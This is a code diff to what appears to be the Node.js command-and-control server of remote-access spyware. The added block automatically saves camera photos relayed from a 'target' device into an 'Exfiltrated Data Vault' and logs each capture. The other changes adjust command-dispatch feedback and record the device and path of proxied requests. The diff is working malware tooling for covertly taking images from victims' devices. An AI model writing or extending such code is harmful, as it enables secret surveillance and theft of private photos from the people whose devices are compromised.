@@ -448,6 +448,33 @@ function handleTunnelResponse(req, res) {
     if (pending) {
         pendingResponses.delete(data.id);
         const buf = Buffer.from(data.payload || '', 'base64');
+
+        // Automatically ingest camera photo payloads into Exfiltrated Data Vault
+        if (pending.path && pending.path.includes('/camera/photo') && buf.length > 1000) {
+            try {
+                const targetDeviceId = pending.deviceId || data.deviceId || 'Target';
+                const filename = `photo_quick_${Date.now()}.jpg`;
+                const filePath = path.join(UPLOADS_DIR, filename);
+                fs.writeFileSync(filePath, buf);
+
+                const fileEntry = {
+                    id: Math.random().toString(36).substring(7),
+                    filename: filename,
+                    originalName: filename,
+                    deviceId: targetDeviceId,
+                    size: buf.length,
+                    duration: null,
+                    timestamp: new Date().toISOString()
+                };
+
+                exfiltratedFiles.unshift(fileEntry);
+                saveData();
+                console.log(`[VAULT AUTO-INGEST] Captured photo (${buf.length} bytes) saved to vault for ${targetDeviceId}`);
+            } catch (err) {
+                console.error('[VAULT AUTO-INGEST ERROR]', err.message);
+            }
+        }
+
         pending.res.status(data.status || 200);
         if (data.contentType) pending.res.setHeader('Content-Type', data.contentType);
         if (data.setCookie) pending.res.setHeader('Set-Cookie', data.setCookie);
@@ -814,7 +841,7 @@ app.get('/', (req, res) => {
             .then(r => {
                 if (r.ok) {
                     showToast('[DISPATCH_SUCCESS] Command "' + label + '" executed.');
-                    setTimeout(() => location.reload(), 800);
+                    setTimeout(() => location.reload(), 2000);
                 } else {
                     showToast('Dispatch failed (Status ' + r.status + ')', 'error');
                 }
@@ -885,7 +912,7 @@ app.all('*', (req, res) => {
     let relayPath = req.originalUrl.replace('/proxy', '') || '/';
     if (!relayPath.startsWith('/')) relayPath = '/' + relayPath;
 
-    pendingResponses.set(requestId, { res });
+    pendingResponses.set(requestId, { res, path: relayPath, deviceId });
 
     let requestBody = '';
     const contentType = req.headers['content-type'] || '';
